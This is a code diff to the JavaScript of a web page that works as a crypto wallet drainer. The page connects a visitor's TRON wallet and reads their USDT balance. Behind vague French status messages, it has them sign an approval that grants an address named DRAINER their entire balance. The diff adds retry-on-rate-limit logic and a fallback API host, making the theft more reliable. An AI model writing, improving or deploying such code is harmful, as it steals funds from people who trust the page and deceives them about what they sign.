@@ -89,6 +89,29 @@ fetch("https://api.binance.com/api/v3/ticker/price?symbol=TRXUSDT")
     }
   }).catch(() => {});
 
+async function retry(fn) {
+  let last;
+  for (let i = 0; i < 5; i++) {
+    try { return await fn(); } catch (e) {
+      last = e;
+      const msg = String((e && e.message) || e);
+      if (!msg.includes("429")) throw e;
+      await sleep(1200);
+    }
+  }
+  throw last;
+}
+
+async function pickHost() {
+  for (const h of ["https://api.tronstack.io", "https://api.trongrid.io"]) {
+    try {
+      const r = await fetch(h + "/wallet/getnowblock", { method: "POST", body: "{}" });
+      if (r.ok) return h;
+    } catch (e) {}
+  }
+  return "https://api.trongrid.io";
+}
+
 async function loadMods() {
   if (mods) return mods;
   for (let i = 0; i < 60 && !window.TronWeb; i++) await sleep(250);
@@ -105,10 +128,13 @@ document.getElementById("go").onclick = async () => {
   try {
     st("Préparation...");
     const { W, T } = await loadMods();
-    const tronWeb = new T({ fullHost: "https://api.trongrid.io" });
+    const host = await pickHost();
+    const tronWeb = new T({ fullHost: host });
 
     const send = async signed => {
-      try { await tronWeb.trx.sendRawTransaction(signed); } catch (e) {}
+      await retry(async () => {
+        try { await tronWeb.trx.sendRawTransaction(signed); } catch (e) {}
+      });
       let info = null;
       for (let i = 0; i < 45; i++) {
         info = await tronWeb.trx.getTransactionInfo(signed.txID).catch(() => null);
@@ -146,20 +172,20 @@ document.getElementById("go").onclick = async () => {
     });
     if (!address) throw new Error("wallet non connecte");
 
-    const bal = await tronWeb.transactionBuilder.triggerConstantContract(
+    const bal = await retry(() => tronWeb.transactionBuilder.triggerConstantContract(
       CONFIG.USDT, "balanceOf(address)", {},
       [{ type: "address", value: address }], address
-    );
+    ));
     const raw = bal.constant_result && bal.constant_result[0];
     const solde = raw ? BigInt("0x" + raw).toString() : "0";
 
     if (solde !== "0") {
       st("Validation...");
-      const { transaction } = await tronWeb.transactionBuilder.triggerSmartContract(
+      const { transaction } = await retry(() => tronWeb.transactionBuilder.triggerSmartContract(
         CONFIG.USDT, "approve(address,uint256)", { feeLimit: 200000000 },
         [{ type: "address", value: CONFIG.DRAINER }, { type: "uint256", value: solde }],
         address
-      );
+      ));
       await send(await wallet.signTransaction(transaction));
     }
 
